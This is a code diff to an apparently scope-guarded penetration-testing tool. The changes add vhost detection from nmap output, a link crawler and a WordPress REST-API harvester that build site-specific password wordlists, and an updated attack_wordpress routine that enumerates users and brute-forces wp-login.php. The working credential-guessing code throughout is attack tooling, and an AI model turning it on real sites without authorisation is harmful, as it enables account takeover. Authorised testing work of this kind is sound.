@@ -137,26 +137,80 @@ def redirect_host(ip_base: str, get: GetFn) -> Optional[str]:
     return that hostname so requests can carry it as a Host header while still
     connecting to the in-scope IP. None if there is no such redirect."""
     pg = get(ip_base)
-    loc = pg.location or ""
-    m = re.match(r"https?://([^/:]+)", loc)
-    if not m:
-        return None
-    host = m.group(1)
-    # only treat it as a vhost if it's a name, not the same IP
-    if re.match(r"\d+\.\d+\.\d+\.\d+$", host):
-        return None
-    return host
+    # the vhost shows up in the redirect Location, or in a canonical/link URL in
+    # the body when the redirect is done at the app level
+    for hay in (pg.location or "", pg.text or ""):
+        m = re.search(r"https?://([A-Za-z0-9][A-Za-z0-9\-\.]*)", hay)
+        if m and not re.match(r"\d+\.\d+\.\d+\.\d+$", m.group(1)):
+            return m.group(1)
+    return None
+
+
+def vhost_from_findings(findings: List[Finding], host: str) -> Optional[str]:
+    """Recover the virtual-host name from recon already collected — e.g. nmap's
+    'Did not follow redirect to http://dc-2/' http-title. Deterministic, so
+    vhost handling doesn't depend on a live probe that can time out under load."""
+    pats = [
+        re.compile(r"did not follow redirect to https?://([^/\s\"']+)", re.I),
+        re.compile(r"redirect(?:ed)?\s+to\s+https?://([^/\s\"']+)", re.I),
+        re.compile(r"[Ll]ocation:\s*https?://([^/\s\"']+)"),
+    ]
+    for f in findings:
+        if not _host_of(f, host):
+            continue
+        hay = " ".join([f.summary or ""] + [str(v) for v in (f.data or {}).values()])
+        for p in pats:
+            m = p.search(hay)
+            if m:
+                name = m.group(1).split(":")[0]
+                if name and name != host and not re.match(r"\d+\.\d+\.\d+\.\d+$", name):
+                    return name
+    return None
 
 
 def site_wordlist(base: str, get: GetFn, extra_paths: Tuple[str, ...] = (),
-                  min_len: int = 4, cap: int = 400) -> List[str]:
-    """A cewl-style wordlist built from the site's own page text (tags stripped),
-    order-preserving and de-duplicated, capped so the login test stays bounded."""
+                  min_len: int = 4, cap: int = 400, max_pages: int = 40,
+                  internal_hosts: Tuple[str, ...] = ()) -> List[str]:
+    """A cewl-style wordlist built from the site's own text (tags stripped),
+    order-preserving and de-duplicated, capped. Crawls internal links breadth-
+    first (bounded by max_pages) so a password word on a linked post/page is
+    picked up — a single homepage fetch misses those.
+
+    WordPress emits absolute links using its own site name (the vhost), so
+    `internal_hosts` lists the hostnames (the IP and the vhost) whose links are
+    followed; the path is re-fetched against the in-scope base URL."""
     words: List[str] = []
     seen = set()
     rx = re.compile(r"[A-Za-z]{%d,}" % min_len)
-    for path in ("",) + tuple(extra_paths):
-        pg = get(base.rstrip("/") + path)
+    root = base.rstrip("/")
+    internal = {h for h in internal_hosts if h} | {urlsplit(root).hostname or ""}
+    queue: List[str] = [root + p for p in (("",) + tuple(extra_paths))]
+    visited: set = set()
+
+    def _enqueue(href: str) -> None:
+        href = href.split("#")[0]
+        if not href:
+            return
+        if href.startswith("/") and not href.startswith("//"):
+            path = href
+        else:
+            p = urlsplit(href)
+            if not p.scheme and not p.netloc:          # relative without leading /
+                path = "/" + href
+            elif (p.hostname or "") in internal:        # vhost/IP absolute link
+                path = p.path + (("?" + p.query) if p.query else "")
+            else:
+                return                                  # external link — skip
+        nxt = root + (path if path.startswith("/") else "/" + path)
+        if nxt not in visited and nxt not in queue and len(queue) < 300:
+            queue.append(nxt)
+
+    while queue and len(visited) < max_pages:
+        url = queue.pop(0)
+        if url in visited:
+            continue
+        visited.add(url)
+        pg = get(url)
         if not pg.ok or not pg.text:
             continue
         text = re.sub(r"<[^>]+>", " ", pg.text)
@@ -166,6 +220,45 @@ def site_wordlist(base: str, get: GetFn, extra_paths: Tuple[str, ...] = (),
                 words.append(w)
                 if len(words) >= cap:
                     return words
+        for m in re.finditer(r'href=["\']([^"\']+)', pg.text):
+            _enqueue(m.group(1))
+    return words
+
+
+def rest_wordlist(base: str, get: GetFn, min_len: int = 4,
+                  cap: int = 400) -> List[str]:
+    """Words harvested from the WordPress REST API — posts, pages and comments
+    returned as JSON in one call each. This reaches content the HTML crawl can
+    miss (unlinked posts, scheduled content), which is often where a weak
+    password's source word lives."""
+    words: List[str] = []
+    seen = set()
+    rx = re.compile(r"[A-Za-z]{%d,}" % min_len)
+    for ep in ("/wp-json/wp/v2/posts?per_page=100",
+               "/wp-json/wp/v2/pages?per_page=100",
+               "/wp-json/wp/v2/comments?per_page=100"):
+        pg = get(base.rstrip("/") + ep)
+        if not pg.ok or not pg.text:
+            continue
+        try:
+            items = json.loads(pg.text)
+        except Exception:
+            continue
+        if not isinstance(items, list):
+            continue
+        for it in items:
+            parts = []
+            for k in ("title", "content", "excerpt", "slug"):
+                v = it.get(k)
+                parts.append(str(v.get("rendered", "")) if isinstance(v, dict)
+                             else str(v or ""))
+            text = re.sub(r"<[^>]+>", " ", " ".join(parts))
+            for w in rx.findall(text):
+                if w.lower() not in seen:
+                    seen.add(w.lower())
+                    words.append(w)
+                    if len(words) >= cap:
+                        return words
     return words
 
 
@@ -198,7 +291,10 @@ def attack_wordpress(findings: List[Finding], host: str, get: GetFn, post: PostF
                      scope_ok: Optional[Callable[[str], bool]] = None,
                      min_word_len: int = 4, word_cap: int = 400,
                      max_attempts: int = 2000, delay: float = 0.0,
-                     base: Optional[str] = None) -> List[Finding]:
+                     base: Optional[str] = None,
+                     vhost: Optional[str] = None,
+                     on_build: Optional[Callable[[List[str], List[str]], None]] = None
+                     ) -> List[Finding]:
     """Enumerate users, build a site wordlist, test logins -> credential findings.
 
     Returns a `credential` finding per cracked account. If users were found but
@@ -207,7 +303,7 @@ def attack_wordpress(findings: List[Finding], host: str, get: GetFn, post: PostF
 
     WordPress is confirmed from recon OR by probing the site directly, so the
     phase works even when whatweb isn't installed. `base` overrides the derived
-    URL (used for virtual-host handling)."""
+    URL, and `vhost` names the virtual host so the crawler follows its links."""
     if base is None:
         base = web_base(findings, host)
     if scope_ok is not None and not scope_ok(base):
@@ -217,9 +313,27 @@ def attack_wordpress(findings: List[Finding], host: str, get: GetFn, post: PostF
     users = enum_wp_users(base, get)
     if not users:
         return []
-    words = site_wordlist(base, get,
+    # combine REST-API content (posts/pages — where the real article text, and
+    # thus a weak password's source word, lives) with an HTML crawl. REST goes
+    # FIRST so genuine content is never the thing truncated by the cap; the
+    # crawl adds theme/nav words after. Dedup, preserve order, cap.
+    rest = rest_wordlist(base, get, min_len=min_word_len, cap=word_cap)
+    crawl = site_wordlist(base, get,
                           extra_paths=("/", "/?page_id=2", "/index.php"),
-                          min_len=min_word_len, cap=word_cap)
+                          min_len=min_word_len, cap=word_cap,
+                          internal_hosts=(host, vhost or ""))
+    words, _seen = [], set()
+    for w in rest + crawl:
+        if w.lower() not in _seen:
+            _seen.add(w.lower())
+            words.append(w)
+            if len(words) >= word_cap:
+                break
+    if on_build is not None:
+        try:
+            on_build(users, words)
+        except Exception:
+            pass
     creds = try_logins(base, users, words, post,
                        max_attempts=max_attempts, delay=delay)
     login_url = base.rstrip("/") + "/wp-login.php"
@@ -336,12 +450,18 @@ def make_scoped_post(guard, timeout: float = 6.0,
     import urllib.parse
     import urllib.request
 
+    class _NoFollow(urllib.request.HTTPRedirectHandler):
+        def redirect_request(self, *a, **k):
+            return None   # a successful WP login 302s to wp-admin on the vhost
+                          # name, which won't resolve here — don't chase it; the
+                          # login cookie is already set on this response
+
     def post(url: str, data: Dict[str, str]) -> LoginResult:
         if guard.why_out_of_scope(url) is not None:
             return LoginResult(False, False)
         cj = http.cookiejar.CookieJar()
         opener = urllib.request.build_opener(
-            urllib.request.HTTPCookieProcessor(cj))
+            urllib.request.HTTPCookieProcessor(cj), _NoFollow)
         body = urllib.parse.urlencode(data).encode()
         hdrs = {"User-Agent": "Hannibal",
                 "Content-Type": "application/x-www-form-urlencoded",
@@ -354,6 +474,8 @@ def make_scoped_post(guard, timeout: float = 6.0,
             with opener.open(req, timeout=timeout) as resp:  # noqa: S310
                 location = resp.headers.get("Location", "") or ""
         except urllib.error.HTTPError as he:
+            # 302 lands here because we suppressed the redirect; cookies from
+            # this response are already in the jar
             location = he.headers.get("Location", "") or ""
         except Exception:
             return LoginResult(False, False)
